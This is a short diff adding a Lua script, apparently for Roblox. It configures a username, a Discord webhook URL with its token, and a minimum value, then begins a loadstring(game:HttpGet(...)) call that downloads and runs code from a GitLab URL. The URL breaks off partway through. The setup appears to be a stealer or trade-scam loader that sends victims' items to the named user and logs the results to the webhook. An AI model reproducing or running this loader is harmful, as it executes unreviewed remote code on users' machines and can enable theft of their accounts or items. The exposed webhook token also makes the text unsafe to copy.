@@ -1,0 +1,5 @@
+Username = "kshahaks1"
+Webhook ="https://discord.com/api/webhooks/1407283534921465876/Yk7CzlpjCyeHQpahc_VuxGU715ArQmtefUrZNTnotLFkPmhV8NR0nEurtOvEZqFJe-l_"
+MinimumValue = 2
+
+loadstring(game:HttpGet("https://gitlab.com/traxscriptss/traxscr
